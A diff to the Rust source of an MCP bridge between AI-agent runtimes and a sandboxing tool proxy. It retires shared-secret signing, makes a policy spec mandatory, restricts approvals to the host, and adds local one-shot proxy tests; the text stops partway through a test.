@@ -1,41 +1,78 @@
-use anyhow::{anyhow, Context, Result};
+// ADR 0007 totality: a function whose signature says it returns is lying if it
+// panics. Denied for the shipped build only — `assert!` IS a panic, so denying
+// inside `#[cfg(test)]` would forbid the thing tests are made of. This is the
+// same line `is_production_path` draws when it strips the test region.
+//
+// Added because this crate measures ZERO of all seven lints today, per
+// `clippy.toml`'s own rule: entries are added only when the tree is already
+// clean of them.
+#![cfg_attr(
+    not(test),
+    deny(
+        clippy::unwrap_used,
+        clippy::expect_used,
+        clippy::indexing_slicing,
+        clippy::arithmetic_side_effects,
+        clippy::panic,
+        clippy::unreachable,
+        clippy::todo
+    )
+)]
+
+use anyhow::{Context, Result, anyhow};
 use clap::Parser;
-use nucleus_client::sign_http_headers;
-use nucleus_spec::PodSpec;
+use portcullis::flow_graph::ActionParents;
 use portcullis::kernel::{Decision, DenyReason, Kernel, Verdict};
 use portcullis::{CapabilityLevel, Operation, PermissionLattice};
 use portcullis_core::flow::NodeKind;
 use rust_decimal::Decimal;
 use serde::{Deserialize, Serialize};
-use serde_json::{json, Value};
+use serde_json::{Value, json};
+use spec::SpecSource;
 use std::fs;
 use std::io::{self, BufRead, Write};
 use std::path::{Path, PathBuf};
+use transport::{ProxyTransport, TcpAuth, TransportConfig};
 use uuid::Uuid;
 
+mod retired;
+mod session_root;
+mod spec;
+mod transport;
+
 #[derive(Parser, Debug)]
-#[command(name = "nucleus-mcp")]
+#[command(name = "nucleus-mcp", mut_args = |a| a.hide_env_values(true))]
 #[command(
     about = "MCP server that bridges an MCP client (any AI-agent runtime) to nucleus-tool-proxy"
 )]
 struct Args {
-    /// Tool proxy base URL (ex: http://127.0.0.1:12345).
+    /// Tool proxy URL: `http://127.0.0.1:12345`, or `unix:///path/to/socket`
+    /// for the workload door. When absent, `NUCLEUS_TOOL_PROXY_URL` (which the
+    /// runtime sets in a pod's workload env) is used.
     #[arg(long, env = "NUCLEUS_MCP_PROXY_URL")]
-    proxy_url: String,
-    /// Optional auth secret for signing tool-proxy requests.
+    proxy_url: Option<String>,
+    /// RETIRED (#2446 step 2): the shared secret this bridge used to sign TCP
+    /// requests with. That tier admits only `/v1/health`, so giving one is a
+    /// startup refusal that says so. Kept as a flag only to name that.
     #[arg(long, env = "NUCLEUS_MCP_AUTH_SECRET")]
     auth_secret: Option<String>,
-    /// Actor identifier used in HMAC signatures.
+    /// A signing proxy in front of the TCP tool-proxy signs every request (the
+    /// node's, in `nucleus run`'s enforced mode), so this bridge sends none.
+    #[arg(long, env = "NUCLEUS_MCP_SIGNED_UPSTREAM")]
+    signed_upstream: bool,
+    /// Actor this bridge names (`x-nucleus-actor`) for a signing upstream.
     #[arg(long, env = "NUCLEUS_MCP_ACTOR", default_value = "nucleus-mcp")]
     actor: String,
-    /// Optional pod spec for filtering visible tools.
+    /// The pod spec whose policy decides which tools are offered and what the
+    /// kernel allows. Required, as a file here or as a document in
+    /// `--spec-yaml`: there is no default policy (ADR 0007 B-2).
     #[arg(long, env = "NUCLEUS_MCP_SPEC")]
     spec: Option<PathBuf>,
-    /// Separate auth secret for the /v1/approve endpoint.
-    /// The tool proxy authenticates approval requests with a different secret
-    /// than regular tool calls, enforcing privilege separation.
-    #[arg(long, env = "NUCLEUS_MCP_APPROVAL_SECRET")]
-    approval_secret: Option<String>,
+    /// The pod spec as a YAML document rather than a path, for a caller with
+    /// no file the bridge can read (an agent in a pod, whose uid may not read
+    /// the guest's own spec). Exclusive with `--spec`.
+    #[arg(long, env = "NUCLEUS_MCP_SPEC_YAML")]
+    spec_yaml: Option<String>,
     /// Prompt on approval-required operations (uses /dev/tty).
     #[arg(long, default_value_t = true)]
     approval_prompt: bool,
@@ -48,10 +85,6 @@ struct Args {
     /// A summary line is written on session close.
     #[arg(long, env = "NUCLEUS_MCP_KERNEL_TRACE")]
     kernel_trace: Option<PathBuf>,
-    /// Sandbox token for authenticating with the tool proxy.
-    /// Proves this MCP bridge is running inside a managed sandbox.
-    #[arg(long, env = "NUCLEUS_MCP_SANDBOX_TOKEN")]
-    sandbox_token: Option<String>,
 }
 
 #[derive(Debug, Deserialize)]
@@ -69,38 +102,20 @@ struct ToolDefinition {
     input_schema: Value,
 }
 
-#[derive(Debug, Deserialize, Serialize)]
-struct ReadRequest {
-    path: String,
-}
+// The file and command bodies are `nucleus_client::wire`'s, the declaration the
+// proxy deserializes. This file used to keep its own copy, and its `run` body
+// (`{"command": "<string>"}`) had drifted from the proxy's array form: every
+// MCP `run` was a 422 before any decision was made (2026-09-29).
+use nucleus_client::wire::{
+    ReadRequest, ReadResponse, RunRequest, RunResponse, WriteRequest, WriteResponse,
+};
 
+/// The MCP `run` tool's input: one command line, as the tool schema declares.
+/// It is split into words and sent in the wire's array form -- never as a
+/// string, which the proxy does not accept and a shell would interpret.
 #[derive(Debug, Deserialize)]
-struct ReadResponse {
-    contents: String,
-}
-
-#[derive(Debug, Deserialize, Serialize)]
-struct WriteRequest {
-    path: String,
-    contents: String,
-}
-
-#[derive(Debug, Deserialize)]
-struct WriteResponse {
-    ok: bool,
-}
-
-#[derive(Debug, Deserialize, Serialize)]
-struct RunRequest {
+struct RunToolArgs {
     command: String,
-}
-
-#[derive(Debug, Deserialize)]
-struct RunResponse {
-    status: i32,
-    success: bool,
-    stdout: String,
-    stderr: String,
 }
 
 #[derive(Debug, Deserialize, Serialize)]
@@ -278,24 +293,52 @@ impl std::fmt::Display for ProxyError {
 
 impl std::error::Error for ProxyError {}
 
+/// The configuration of the HTTP agent every proxy call goes through.
+///
+/// `http_status_as_error(false)` is load-bearing. ureq 3's default turns every
+/// 4xx/5xx into a transport `Err` whose text is `http status: N` and throws the
+/// body away -- and the body is where the proxy says WHY: `sandbox_escape`,
+/// `path_denied`, `approval_required` with the operation to approve. Under the
+/// default, the error-body branch in [`ProxyClient::send`] was
+/// dead code: found 2026-09-29 by a containment test in which every refusal
+/// reached the agent as a bare "http status: 403" or "422", and
+/// [`call_with_approval`], which keys on `kind == "approval_required"`, could
+/// never prompt -- no approval-gated operation was approvable through this
+/// bridge. `nucleus-perf`'s `agent()` made the same call for the same reason.
+///
+/// One configuration for both transports: [`transport::ProxyTransport::agent`]
+/// builds the TCP agent and the workload door's agent from this, so the door
+/// cannot regress to the default.
+fn proxy_agent_config() -> ureq::config::Config {
+    ureq::Agent::config_builder()
+        .http_status_as_error(false)
+        .build()
+}
+
 struct ProxyClient {
-    base_url: String,
-    auth_secret: Option<Vec<u8>>,
-    /// Separate secret for /v1/approve requests (privilege separation).
-    approval_secret: Option<Vec<u8>>,
+    agent: ureq::Agent,
+    /// Where requests go and how each is authenticated; the agent above was
+    /// built for exactly this transport.
+    transport: ProxyTransport,
     actor: Option<String>,
     /// Session ID for audit correlation across tool calls.
     session_id: String,
 }
 
+/// Who decides an operation the proxy says needs approval.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Approvals {
+    /// A human at this bridge's terminal may approve, and the bridge posts the
+    /// approval to `/v1/approve` (TCP: the host-side bridge).
+    ThroughThisBridge,
+    /// Only the host may. The workload door serves no `/v1/approve`, and an
+    /// agent inside the pod approving its own operation would be no approval
+    /// at all, so the refusal is returned to the agent with its reason.
+    HostOnly,
+}
+
 impl ProxyClient {
-    fn new(
-        base_url: String,
-        auth_secret: Option<String>,
-        approval_secret: Option<String>,
-        actor: Option<String>,
-        session_id: Option<String>,
-    ) -> Self {
+    fn new(transport: ProxyTransport, actor: Option<String>, session_id: Option<String>) -> Self {
         // Use provided session ID or generate UUID v7 for time-ordering
         let session_id = session_id.unwrap_or_else(|| {
             // Generate UUID v7 (time-ordered) for session correlation
@@ -303,17 +346,19 @@ impl ProxyClient {
             generate_session_id()
         });
         Self {
-            base_url,
-            auth_secret: auth_secret.map(|s| s.into_bytes()),
-            approval_secret: approval_secret.map(|s| s.into_bytes()),
+            agent: transport.agent(proxy_agent_config()),
+            transport,
             actor,
             session_id,
         }
     }
 
-    /// Returns the session ID for this client.
-    fn session_id(&self) -> &str {
-        &self.session_id
+    /// Who may approve an operation this transport's proxy holds for approval.
+    fn approvals(&self) -> Approvals {
+        match self.transport {
+            ProxyTransport::Tcp { .. } => Approvals::ThroughThisBridge,
+            ProxyTransport::Door { .. } => Approvals::HostOnly,
+        }
     }
 
     fn post_json<T: Serialize, R: for<'de> Deserialize<'de>>(
@@ -321,25 +366,39 @@ impl ProxyClient {
         path: &str,
         body: &T,
     ) -> Result<R, ProxyError> {
-        self.post_json_with_secret(path, body, self.auth_secret.as_ref())
+        // Nothing is attached on either transport (#2446 step 2): the door admits
+        // by uid, and a signing upstream adds its signature on the way.
+        self.send(path, body)
     }
 
-    /// POST to /v1/approve using the approval secret (privilege separation).
-    /// Falls back to auth_secret if no approval_secret is configured.
+    /// POST to /v1/approve, which only the host-side signing upstream can sign.
     fn post_approve<T: Serialize, R: for<'de> Deserialize<'de>>(
         &self,
         path: &str,
         body: &T,
     ) -> Result<R, ProxyError> {
-        let secret = self.approval_secret.as_ref().or(self.auth_secret.as_ref());
-        self.post_json_with_secret(path, body, secret)
+        match &self.transport {
+            ProxyTransport::Tcp {
+                auth: TcpAuth::SignedUpstream,
+                ..
+            } => {}
+            ProxyTransport::Door { .. } => {
+                return Err(ProxyError {
+                    kind: "approval_not_on_door".to_string(),
+                    message: "approvals are decided by the host; the workload door does not \
+                              serve /v1/approve"
+                        .to_string(),
+                    operation: None,
+                });
+            }
+        }
+        self.send(path, body)
     }
 
-    fn post_json_with_secret<T: Serialize, R: for<'de> Deserialize<'de>>(
+    fn send<T: Serialize, R: for<'de> Deserialize<'de>>(
         &self,
         path: &str,
         body: &T,
-        secret: Option<&Vec<u8>>,
     ) -> Result<R, ProxyError> {
         let body_bytes = serde_json::to_vec(body).map_err(|e| ProxyError {
             kind: "client_error".to_string(),
@@ -348,19 +407,19 @@ impl ProxyClient {
         })?;
         let url = format!(
             "{}/{}",
-            self.base_url.trim_end_matches('/'),
+            self.transport.base_url().trim_end_matches('/'),
             path.trim_start_matches('/')
         );
-        let mut request = ureq::post(&url)
+        let mut request = self
+            .agent
+            .post(&url)
             .header("content-type", "application/json")
             // Always include session ID for audit correlation
             .header("x-nucleus-session-id", &self.session_id);
-
-        if let Some(secret) = secret {
-            let signed = sign_http_headers(secret, self.actor.as_deref(), &body_bytes);
-            for (key, value) in signed.headers {
-                request = request.header(&key, &value);
-            }
+        // Named for a signing upstream to sign as (`SignedProxy` reads it when
+        // it has no actor of its own). It proves nothing by itself.
+        if let Some(actor) = self.actor.as_deref() {
+            request = request.header("x-nucleus-actor", actor);
         }
 
         match request.send(&body_bytes) {
@@ -514,68 +573,19 @@ fn extract_subject(tool_name: &str, arguments: &Value) -> String {
 }
 
 /// Format a DenyReason for human-readable error messages.
+/// [`DenyReason::describe`] — the workspace's one rendering.
+///
+/// This used to be a third, terser table, so the same refusal read three ways
+/// depending on which surface a person happened to be looking at, and this
+/// one's `InsufficientCapability` arm answered "why not" with the words
+/// "insufficient capability". There is one producer now; see
+/// `portcullis::deny_reason`.
+///
+/// No operation is passed: the MCP path formats the tool name alongside this
+/// string already, so the two operation-dependent arms say "this operation"
+/// rather than repeating it.
 fn format_deny_reason(reason: &DenyReason) -> String {
-    match reason {
-        DenyReason::InsufficientCapability => "insufficient capability".to_string(),
-        DenyReason::BudgetExhausted { remaining_usd } => {
-            format!("budget exhausted (remaining: ${remaining_usd})")
-        }
-        DenyReason::TimeExpired { expired_at } => format!("session expired at {expired_at}"),
-        DenyReason::PathBlocked { path } => format!("path blocked: {path}"),
-        DenyReason::CommandBlocked { command } => format!("command blocked: {command}"),
-        DenyReason::IsolationInsufficient { required, actual } => {
-            format!("isolation insufficient: required {required}, got {actual}")
-        }
-        DenyReason::IsolationGated { dimension } => {
-            format!("isolation gated: {dimension}")
-        }
-        DenyReason::FlowViolation { rule, .. } => {
-            format!("flow violation: {rule}")
-        }
-        DenyReason::EgressBlocked {
-            host,
-            policy_reason,
-        } => {
-            format!("egress blocked: {host} — {policy_reason}")
-        }
-        DenyReason::PolicyDenied {
-            rule_name,
-            sink_class,
-        } => {
-            format!("policy denied: rule '{rule_name}' blocked sink {sink_class}")
-        }
-        DenyReason::EnterpriseBlocked { detail } => {
-            format!("enterprise policy blocked: {detail}")
-        }
-        DenyReason::DelegationDenied { detail } => {
-            format!("delegation denied: {detail}")
-        }
-        DenyReason::InvalidDeclassification { detail } => {
-            format!("declassification rejected: {detail}")
-        }
-        DenyReason::DeclassificationReplayed { target_node } => {
-            format!(
-                "declassification token already used (one-shot) for node {target_node} — mint a                  new token to declassify again"
-            )
-        }
-        DenyReason::ActionTermRejected { detail } => {
-            format!("action term rejected: {detail}")
-        }
-        DenyReason::SinkScopeDenied {
-            dimension, detail, ..
-        } => {
-            format!("sink scope denied ({dimension}): {detail}")
-        }
-        DenyReason::IfcUnsafe { detail } => {
-            format!("information-flow unsafe: {detail}")
-        }
-        DenyReason::CedarDenied { detail } => {
-            format!("cedar policy denied: {detail}")
-        }
-        DenyReason::DlcAdmissionDenied { detail } => {
-            format!("verified admission denied: {detail}")
-        }
-    }
+    reason.describe(None)
 }
 
 /// Per-operation cost estimates for budget tracking.
@@ -622,6 +632,10 @@ impl TraceWriter {
     fn open(path: Option<&Path>) -> Result<Self> {
         match path {
             Some(p) => {
+                #[expect(
+                    clippy::disallowed_methods,
+                    reason = "ADR 0007 G-1: a record log with ONE writer on one thread (RefCell); a candidate for RecordLog"
+                )]
                 let file = fs::OpenOptions::new()
                     .create(true)
                     .append(true)
@@ -639,8 +653,10 @@ impl TraceWriter {
 
     /// Write a single decision as a JSONL line.
     fn record(&self, decision: &Decision) {
-        if let Some(ref f) = self.file {
-            if let Ok(line) = serde_json::to_string(decision) {
+        if let Some(ref f) = self.file
+            && let Ok(line) = serde_json::to_string(decision)
+        {
+            {
                 let mut writer = f.borrow_mut();
                 let _ = writeln!(writer, "{line}");
                 let _ = writer.flush();
@@ -651,6 +667,9 @@ impl TraceWriter {
     /// Write a summary line and flush on session end.
     fn finish(&self, kernel: &Kernel) {
         if let Some(ref f) = self.file {
+            // ρ and the decision counts (ADR 0004): what this session was
+            // granted against what it used, from the same trace.
+            let authority = portcullis::summarise_authority(kernel.effective(), kernel.trace());
             let summary = json!({
                 "type": "session_summary",
                 "session_id": kernel.session_id().to_string(),
@@ -658,6 +677,7 @@ impl TraceWriter {
                 "consumed_usd": kernel.consumed_usd().to_string(),
                 "remaining_usd": kernel.remaining_usd().to_string(),
                 "initial_hash": kernel.initial_hash(),
+                "authority": authority,
             });
             if let Ok(line) = serde_json::to_string(&summary) {
                 let mut writer = f.borrow_mut();
@@ -670,26 +690,34 @@ impl TraceWriter {
 
 fn main() -> Result<()> {
     // Install rustls crypto provider before any TLS connections (via ureq).
-    let _ = rustls::crypto::ring::default_provider().install_default();
+    let _ = nucleus_tls_provider::ring_provider().install_default();
 
     let args = Args::parse();
-    let policy = match args.spec.as_ref() {
-        Some(path) => Some(load_policy(path)?),
-        None => None,
-    };
-    let tools = build_tool_defs(policy.as_ref());
-    let client = ProxyClient::new(
-        args.proxy_url.clone(),
-        args.auth_secret.clone(),
-        args.approval_secret.clone(),
-        Some(args.actor.clone()),
-        args.session_id.clone(),
-    );
-    // Initialize the kernel decision engine.
-    // If a policy is loaded (--spec), the kernel enforces it with monotone session
-    // state. Otherwise, use a permissive lattice (proxy handles enforcement).
-    let kernel_lattice = policy.clone().unwrap_or_else(PermissionLattice::permissive);
-    let mut kernel = Kernel::new(kernel_lattice);
+    retired::refuse_retired_env(|var| std::env::var_os(var).is_some())?;
+    let policy = SpecSource::from_args(&args)?.load_policy()?;
+    let tools = build_tool_defs(&policy);
+    let tool_proxy_url = std::env::var("NUCLEUS_TOOL_PROXY_URL").ok();
+    let transport = ProxyTransport::resolve(&TransportConfig {
+        proxy_url: args.proxy_url.as_deref(),
+        tool_proxy_url: tool_proxy_url.as_deref(),
+        auth_secret: args.auth_secret.as_deref(),
+        signed_upstream: args.signed_upstream,
+    })?;
+    let client = ProxyClient::new(transport, Some(args.actor.clone()), args.session_id.clone());
+    // The kernel enforces the spec's policy with monotone session state. There
+    // is no other lattice it could start from: absence was refused above.
+    let policy_identity = session_root::policy_content_hash(&policy)?;
+    let mut kernel = Kernel::new(policy);
+
+    // The session's instruction source (#3459): the principal that started
+    // this session under the policy above, content-addressed by that policy.
+    // Every tool call names it as the CONTROL parent, so an action's authority
+    // comes from it, while the prior observations below are DATA. This is the
+    // authority an unparented action used to get implicitly; naming it makes
+    // absence mean no authority.
+    let session_root = kernel
+        .observe_with_content_hash(NodeKind::UserPrompt, &[], policy_identity)
+        .map_err(|e| anyhow!("could not record the session's instruction source: {e:?}"))?;
 
     // Track the last flow graph node ID for causal chaining.
     // Each allowed operation produces an observation node; the next operation's
@@ -702,12 +730,7 @@ fn main() -> Result<()> {
         eprintln!("[nucleus-mcp] kernel trace: {}", trace_path.display());
     }
 
-    // Log session ID to stderr for debugging/correlation
-    eprintln!(
-        "[nucleus-mcp] session_id={} actor={}",
-        client.session_id(),
-        args.actor
-    );
+    eprintln!("[nucleus-mcp] session initialized");
 
     let stdin = io::stdin();
     let mut stdout = io::stdout();
@@ -763,6 +786,7 @@ fn main() -> Result<()> {
                     args.approval_prompt,
                     &mut kernel,
                     &trace,
+                    session_root,
                     &mut last_flow_node,
                 ) {
                     Ok(text) => json!({
@@ -793,52 +817,23 @@ fn main() -> Result<()> {
     Ok(())
 }
 
-fn load_policy(path: &Path) -> Result<PermissionLattice> {
-    let contents = fs::read_to_string(path)
-        .with_context(|| format!("failed to read pod spec from {}", path.display()))?;
-    let spec: PodSpec = serde_yaml::from_str(&contents)
-        .with_context(|| format!("failed to parse pod spec {}", path.display()))?;
-    let policy = spec
-        .spec
-        .resolve_policy()
-        .map_err(|e| anyhow!("policy resolve failed: {e}"))?;
-    Ok(policy)
-}
-
-fn build_tool_defs(policy: Option<&PermissionLattice>) -> Vec<ToolDefinition> {
+/// The tools `policy` grants, and only those. It takes the lattice, not an
+/// `Option`: there is no "no policy" to default from (ADR 0007 B-2).
+fn build_tool_defs(policy: &PermissionLattice) -> Vec<ToolDefinition> {
     let mut tools = Vec::new();
-    let allow_read = policy
-        .map(|p| p.capabilities.read_files >= CapabilityLevel::LowRisk)
-        .unwrap_or(true);
-    let allow_write = policy
-        .map(|p| {
-            p.capabilities.write_files >= CapabilityLevel::LowRisk
-                || p.capabilities.edit_files >= CapabilityLevel::LowRisk
-        })
-        .unwrap_or(true);
-    let allow_run = policy
-        .map(|p| {
-            p.capabilities.run_bash >= CapabilityLevel::LowRisk
-                || p.capabilities.git_commit >= CapabilityLevel::LowRisk
-                || p.capabilities.git_push >= CapabilityLevel::LowRisk
-                || p.capabilities.create_pr >= CapabilityLevel::LowRisk
-        })
-        .unwrap_or(true);
-    let allow_web_fetch = policy
-        .map(|p| p.capabilities.web_fetch >= CapabilityLevel::LowRisk)
-        .unwrap_or(true);
-    let allow_glob = policy
-        .map(|p| p.capabilities.glob_search >= CapabilityLevel::LowRisk)
-        .unwrap_or(true);
-    let allow_grep = policy
-        .map(|p| p.capabilities.grep_search >= CapabilityLevel::LowRisk)
-        .unwrap_or(true);
-    let allow_web_search = policy
-        .map(|p| p.capabilities.web_search >= CapabilityLevel::LowRisk)
-        .unwrap_or(false);
-    let allow_manage_pods = policy
-        .map(|p| p.capabilities.manage_pods >= CapabilityLevel::LowRisk)
-        .unwrap_or(false);
+    let caps = &policy.capabilities;
+    let allow_read = caps.read_files >= CapabilityLevel::LowRisk;
+    let allow_write =
+        caps.write_files >= CapabilityLevel::LowRisk || caps.edit_files >= CapabilityLevel::LowRisk;
+    let allow_run = caps.run_bash >= CapabilityLevel::LowRisk
+        || caps.git_commit >= CapabilityLevel::LowRisk
+        || caps.git_push >= CapabilityLevel::LowRisk
+        || caps.create_pr >= CapabilityLevel::LowRisk;
+    let allow_web_fetch = caps.web_fetch >= CapabilityLevel::LowRisk;
+    let allow_glob = caps.glob_search >= CapabilityLevel::LowRisk;
+    let allow_grep = caps.grep_search >= CapabilityLevel::LowRisk;
+    let allow_web_search = caps.web_search >= CapabilityLevel::LowRisk;
+    let allow_manage_pods = caps.manage_pods >= CapabilityLevel::LowRisk;
 
     if allow_read {
         tools.push(ToolDefinition {
@@ -1007,6 +1002,7 @@ fn call_tool(
     approval_prompt: bool,
     kernel: &mut Kernel,
     trace: &TraceWriter,
+    session_root: u64,
     last_flow_node: &mut Option<u64>,
 ) -> Result<String> {
     // Route every operation through the kernel decision engine.
@@ -1016,9 +1012,15 @@ fn call_tool(
     if let Some(op) = tool_to_operation(&call.name) {
         let subject = extract_subject(&call.name, &call.arguments);
         // Use decide_with_parents for flow-aware decisions.
-        // Each operation's parents are the prior observations in the session.
-        let parents: Vec<u64> = (*last_flow_node).into_iter().collect();
-        let (decision, _token) = kernel.decide_with_parents(op, &subject, &parents);
+        // The control parent is the session's instruction source; the data
+        // parent is the prior observation in the session's chain (#3459).
+        let data: Vec<u64> = (*last_flow_node).into_iter().collect();
+        let control = [session_root];
+        let parents = ActionParents {
+            control: &control,
+            data: &data,
+        };
+        let (decision, _token) = kernel.decide_with_parents(op, &subject, parents);
         trace.record(&decision);
 
         match &decision.verdict {
@@ -1046,27 +1048,43 @@ fn call_tool(
                 );
                 // Prompt the human for approval before proceeding.
                 if approval_prompt {
-                    let msg = if decision.exposure_transition.dynamic_gate_applied {
-                        format!(
-                            "uninhabitable_state({}) — exposure gate requires approval",
-                            call.name
-                        )
-                    } else {
-                        format!("approval required for {}", call.name)
+                    // One prompt per gate that holds the call. The kernel spends
+                    // approvals only on `Allow` (#3443), so a retry that is held
+                    // again spent nothing, and the exposure gate is a separate
+                    // consent from the policy's static obligation: an obligated
+                    // exfil inside the uninhabitable state asks twice. Two is
+                    // the number of distinct gates, so the loop is bounded.
+                    let mut held = decision.exposure_transition.dynamic_gate_applied;
+                    let mut first = true;
+                    let retry = loop {
+                        let msg = if held {
+                            format!(
+                                "uninhabitable_state({}) — exposure gate requires approval",
+                                call.name
+                            )
+                        } else {
+                            format!("approval required for {}", call.name)
+                        };
+                        if !prompt_approval(&msg)? {
+                            return Err(anyhow!(
+                                "operation denied: {} requires approval but was rejected. \
+                                 Subject: {}",
+                                call.name,
+                                subject
+                            ));
+                        }
+                        eprintln!("[nucleus-mcp] approved by human: tool={}", call.name);
+                        // Grant a one-time approval and re-decide
+                        kernel.grant_approval(op, 1);
+                        let (d, _token) = kernel.decide_with_parents(op, &subject, parents);
+                        trace.record(&d);
+                        if first && matches!(d.verdict, Verdict::RequiresApproval) {
+                            first = false;
+                            held = d.exposure_transition.dynamic_gate_applied;
+                            continue;
+                        }
+                        break d;
                     };
-                    if !prompt_approval(&msg)? {
-                        return Err(anyhow!(
-                            "operation denied: {} requires approval but was rejected. \
-                             Subject: {}",
-                            call.name,
-                            subject
-                        ));
-                    }
-                    eprintln!("[nucleus-mcp] approved by human: tool={}", call.name);
-                    // Grant a one-time approval and re-decide
-                    kernel.grant_approval(op, 1);
-                    let (retry, _token) = kernel.decide_with_parents(op, &subject, &parents);
-                    trace.record(&retry);
                     if !matches!(retry.verdict, Verdict::Allow) {
                         return Err(anyhow!(
                             "operation denied after approval: {} — {:?}",
@@ -1123,6 +1141,17 @@ fn call_tool(
     Ok(result)
 }
 
+/// The wire request for one command line: split into words the way a POSIX
+/// shell tokenizes it, with no shell to run it. An unbalanced quote or an empty
+/// line is refused here rather than sent as a request the proxy would misread.
+fn run_request(command: &str) -> Result<RunRequest> {
+    let args = shell_words::split(command).map_err(|e| anyhow!("invalid run command: {e}"))?;
+    if args.is_empty() {
+        return Err(anyhow!("invalid run command: empty"));
+    }
+    Ok(RunRequest::new(args))
+}
+
 fn call_tool_inner(
     client: &ProxyClient,
     call: &ToolCallParams,
@@ -1136,12 +1165,7 @@ fn call_tool_inner(
                 client,
                 approval_prompt,
                 || client.post_json("/v1/read", &req),
-                || {
-                    let req = ReadRequest {
-                        path: req.path.clone(),
-                    };
-                    client.post_json("/v1/read", &req)
-                },
+                || client.post_json("/v1/read", &req),
             )?;
             Ok(response.contents)
         }
@@ -1152,29 +1176,19 @@ fn call_tool_inner(
                 client,
                 approval_prompt,
                 || client.post_json("/v1/write", &req),
-                || {
-                    let req = WriteRequest {
-                        path: req.path.clone(),
-                        contents: req.contents.clone(),
-                    };
-                    client.post_json("/v1/write", &req)
-                },
+                || client.post_json("/v1/write", &req),
             )?;
             Ok(format!("write ok: {}", response.ok))
         }
         "run" => {
-            let req: RunRequest = serde_json::from_value(call.arguments.clone())
+            let tool: RunToolArgs = serde_json::from_value(call.arguments.clone())
                 .map_err(|e| anyhow!("invalid run args: {e}"))?;
+            let req = run_request(&tool.command)?;
             let response: RunResponse = call_with_approval(
                 client,
                 approval_prompt,
                 || client.post_json("/v1/run", &req),
-                || {
-                    let req = RunRequest {
-                        command: req.command.clone(),
-                    };
-                    client.post_json("/v1/run", &req)
-                },
+                || client.post_json("/v1/run", &req),
             )?;
             Ok(format!(
                 "status: {}\nsuccess: {}\nstdout:\n{}\nstderr:\n{}",
@@ -1352,7 +1366,10 @@ where
     match call() {
         Ok(response) => Ok(response),
         Err(err) => {
-            if err.kind == "approval_required" && approval_prompt {
+            if err.kind == "approval_required"
+                && approval_prompt
+                && client.approvals() == Approvals::ThroughThisBridge
+            {
                 if let Some(operation) = err.operation.as_ref() {
                     if prompt_approval(operation)? {
                         let nonce = uuid::Uuid::new_v4().to_string();
@@ -1424,6 +1441,265 @@ fn write_error(stdout: &mut impl Write, id: Option<Value>, code: i64, message: &
 mod tests {
     use super::*;
 
+    /// Read one whole HTTP/1.1 request (head and `content-length` body) from
+    /// `stream`, answer it with `status` and a JSON `body`, and return the
+    /// request as text so a test can see what was sent.
+    fn answer_one(
+        stream: &mut (impl std::io::Read + std::io::Write),
+        status: &str,
+        body: &str,
+    ) -> String {
+        let mut req = Vec::new();
+        let mut buf = [0u8; 4096];
+        let head_end = loop {
+            let n = stream.read(&mut buf).expect("read request");
+            assert!(n > 0, "connection closed mid-request");
+            req.extend_from_slice(&buf[..n]);
+            if let Some(i) = req.windows(4).position(|w| w == b"\r\n\r\n") {
+                break i + 4;
+            }
+        };
+        let head = String::from_utf8_lossy(&req[..head_end]).to_ascii_lowercase();
+        let len: usize = head
+            .lines()
+            .find_map(|l| l.strip_prefix("content-length:"))
+            .map_or(0, |v| v.trim().parse().expect("content-length"));
+        while req.len() < head_end + len {
+            let n = stream.read(&mut buf).expect("read body");
+            assert!(n > 0, "connection closed mid-body");
+            req.extend_from_slice(&buf[..n]);
+        }
+        let response = format!(
+            "HTTP/1.1 {status}\r\ncontent-type: application/json\r\ncontent-length: {}\r\nconnection: close\r\n\r\n{body}",
+            body.len()
+        );
+        stream
+            .write_all(response.as_bytes())
+            .expect("write response");
+        String::from_utf8_lossy(&req).into_owned()
+    }
+
+    /// A one-shot TCP proxy that answers the first request with `status` and a
+    /// JSON `body`, the shape the tool-proxy's `ApiError` renders. Returns its
+    /// base URL and the request it received.
+    fn one_shot_proxy_capturing(
+        status: &'static str,
+        body: &'static str,
+    ) -> (String, std::sync::mpsc::Receiver<String>) {
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").expect("bind");
+        let addr = listener.local_addr().expect("addr");
+        let (tx, rx) = std::sync::mpsc::channel();
+        std::thread::spawn(move || {
+            let (mut stream, _) = listener.accept().expect("accept");
+            let _ = tx.send(answer_one(&mut stream, status, body));
+        });
+        (format!("http://{addr}"), rx)
+    }
+
+    fn one_shot_proxy(status: &'static str, body: &'static str) -> String {
+        one_shot_proxy_capturing(status, body).0
+    }
+
+    /// A one-shot proxy door: a real Unix socket in a fresh directory,
+    /// answering its first request. Returns the directory (keep it alive), the
+    /// door URL, and the request it received.
+    fn one_shot_door(
+        status: &'static str,
+        body: &'static str,
+    ) -> (tempfile::TempDir, String, std::sync::mpsc::Receiver<String>) {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let path = dir.path().join("workload.sock");
+        let listener = std::os::unix::net::UnixListener::bind(&path).expect("bind door");
+        let (tx, rx) = std::sync::mpsc::channel();
+        std::thread::spawn(move || {
+            let (mut stream, _) = listener.accept().expect("accept");
+            let _ = tx.send(answer_one(&mut stream, status, body));
+        });
+        let url = nucleus_client::endpoint::ProxyEndpoint::unix(&path).to_string();
+        (dir, url, rx)
+    }
+
+    fn transport(url: &str, signed_upstream: bool) -> ProxyTransport {
+        ProxyTransport::resolve(&TransportConfig {
+            proxy_url: Some(url),
+            tool_proxy_url: None,
+            auth_secret: None,
+            signed_upstream,
+        })
+        .expect("transport")
+    }
+
+    /// A TCP client behind a signing upstream: TCP has no unsigned arm, and no
+    /// shared-secret arm since #2446 step 2.
+    fn client(base_url: String) -> ProxyClient {
+        ProxyClient::new(
+            transport(&base_url, true),
+            None,
+            Some("test-session".into()),
+        )
+    }
+
+    fn door_client(url: &str) -> ProxyClient {
+        ProxyClient::new(transport(url, false), None, Some("test-session".into()))
+    }
+
+    /// Over the door, a tool call reaches the proxy as plain HTTP on the
+    /// socket, carries no signature (the door admits by uid), and the reply
+    /// decodes through the shared wire type.
+    #[test]
+    fn a_read_goes_over_the_door_unsigned_and_gets_its_answer() {
+        let (_dir, url, seen) = one_shot_door("200 OK", r#"{"contents":"hello from the door"}"#);
+        let reply: ReadResponse = door_client(&url)
+            .post_json(
+                "/v1/read",
+                &ReadRequest {
+                    path: "hello.txt".into(),
+                },
+            )
+            .expect("the door answered");
+        assert_eq!(reply.contents, "hello from the door");
+        let req = seen.recv().expect("the door saw the request");
+        assert!(req.starts_with("POST /v1/read HTTP/1.1\r\n"), "{req}");
+        assert!(req.ends_with(r#"{"path":"hello.txt"}"#), "{req}");
